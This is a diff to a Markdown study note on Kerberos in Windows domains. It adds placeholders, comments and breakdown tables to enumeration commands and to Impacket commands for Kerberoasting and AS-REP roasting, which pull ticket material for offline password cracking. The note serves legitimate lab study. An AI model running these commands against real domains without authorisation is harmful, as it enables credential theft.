@@ -2,6 +2,9 @@
 
 ## Objective
 
+> **Command format:** Replace values written as `__LIKE_THIS__` with the matching target or lab value. See the [Command and Placeholder Style Guide](../COMMAND-STYLE.md) for placeholder names, command comments and breakdown labels.
+
+
 Understand how Kerberos authentication works in a Windows domain, recognise the accounts and configurations relevant to common Kerberos assessments, and distinguish AS-REP roasting from Kerberoasting.
 
 ## 1. Core concepts
@@ -18,18 +21,50 @@ Common Kerberos ports include TCP/UDP 88. Time synchronisation matters because e
 ## 2. Identify Kerberos and domain context
 
 ~~~bash
-nmap -Pn -sV -p88,464 DC_IP
-dig @DC_IP _kerberos._tcp.DOMAIN SRV
+# Scan selected ports and identify the services exposed by the target.
+nmap -Pn -sV -p88,464 __DC_IP__
+# Ask DNS for the specified domain service record.
+dig @__DC_IP__ _kerberos._tcp.__DOMAIN_FQDN__ SRV
 ~~~
+
+**Command breakdown**
+
+| Part | Type | Meaning |
+|---|---|---|
+| `nmap` | Command/tool | Scans a target and reports open ports and detected services. |
+| `__DC_IP__` | Placeholder | IP address of the Domain Controller. |
+| `-Pn` | Flag/option | Skips host discovery and scans the target as if it is online. |
+| `-sV` | Flag/option | Attempts to identify the service and its version. |
+| `dig` | Command/tool | Sends a DNS query and displays the DNS response. |
+| `__DOMAIN_FQDN__` | Placeholder | Full DNS domain name, for example corp.example.local. |
+| `SRV` | Argument / query value | DNS record type used to request service records, which can identify a service host and port. |
+| `_kerberos._tcp` | Fixed syntax | Fixed DNS service-record name used to locate Kerberos over TCP. |
+
 
 On Windows:
 
 ~~~cmd
+REM Run this command as part of the enumeration or access check described in this section.
 echo %USERDOMAIN%
+REM Run this command as part of the enumeration or access check described in this section.
 echo %LOGONSERVER%
-nltest /dsgetdc:DOMAIN
+REM Query domain or Domain Controller information.
+nltest /dsgetdc:__DOMAIN_FQDN__
+REM Display the Windows Time service status.
 w32tm /query /status
 ~~~
+
+**Command breakdown**
+
+| Part | Type | Meaning |
+|---|---|---|
+| `nltest` | Command/tool | Windows command used to query domain and Domain Controller information. |
+| `__DOMAIN_FQDN__` | Placeholder | Full DNS domain name, for example corp.example.local. |
+| `/dsgetdc:` | Flag/option | For nltest, requests information about a Domain Controller for the named domain. |
+| `w32tm` | Command/tool | Windows Time command used to query or manage time settings. |
+| `/query` | Flag/option | For w32tm, requests information instead of changing settings. |
+| `/status` | Flag/option | For w32tm, displays the current time service status. |
+
 
 ## 3. SPNs and Kerberoasting
 
@@ -40,8 +75,22 @@ The returned service-ticket material can be assessed offline. The risk depends h
 With Impacket, a common lab command is:
 
 ~~~bash
-impacket-GetUserSPNs 'DOMAIN/USER:PASSWORD' -dc-ip DC_IP -request
+# Find SPN accounts and, where requested, obtain service-ticket material.
+impacket-GetUserSPNs '__DOMAIN_FQDN__/__USERNAME__:__PASSWORD__' -dc-ip __DC_IP__ -request
 ~~~
+
+**Command breakdown**
+
+| Part | Type | Meaning |
+|---|---|---|
+| `impacket-GetUserSPNs` | Command/tool | Finds accounts with SPNs and can request their Kerberos service tickets. |
+| `__DOMAIN_FQDN__` | Placeholder | Full DNS domain name, for example corp.example.local. |
+| `__USERNAME__` | Placeholder | Account name to use. |
+| `__PASSWORD__` | Placeholder | Password for that account. Do not put real passwords in public notes or shell history. |
+| `__DC_IP__` | Placeholder | IP address of the Domain Controller. |
+| `-dc-ip` | Flag/option | Sets the IP address of the Domain Controller. |
+| `-request` | Flag/option | For GetUserSPNs, requests service tickets for accounts with SPNs. |
+
 
 The script may also be named GetUserSPNs.py depending on the installation. Use its help output to confirm syntax.
 
@@ -56,8 +105,23 @@ Kerberos pre-authentication normally requires a client to prove knowledge of its
 With Impacket:
 
 ~~~bash
-impacket-GetNPUsers 'DOMAIN/' -usersfile users.txt -dc-ip DC_IP -format hashcat -no-pass
+# Check the supplied account list for accounts that do not require Kerberos pre-authentication.
+impacket-GetNPUsers '__DOMAIN_FQDN__/' -usersfile __USER_LIST_FILE__ -dc-ip __DC_IP__ -format hashcat -no-pass
 ~~~
+
+**Command breakdown**
+
+| Part | Type | Meaning |
+|---|---|---|
+| `impacket-GetNPUsers` | Command/tool | Checks user accounts for the Kerberos no-pre-authentication condition. |
+| `__DOMAIN_FQDN__` | Placeholder | Full DNS domain name, for example corp.example.local. |
+| `__USER_LIST_FILE__` | Placeholder | Path to a text file containing one username per line. |
+| `__DC_IP__` | Placeholder | IP address of the Domain Controller. |
+| `-usersfile` | Flag/option | For GetNPUsers, reads usernames from the specified file. |
+| `-dc-ip` | Flag/option | Sets the IP address of the Domain Controller. |
+| `-format` | Flag/option | Selects the output format. |
+| `-no-pass` | Flag/option | Does not ask for a password. |
+
 
 Use the tool's help to confirm options for the installed version. The test requires a valid target account name; it does not mean arbitrary usernames will return useful data.
 
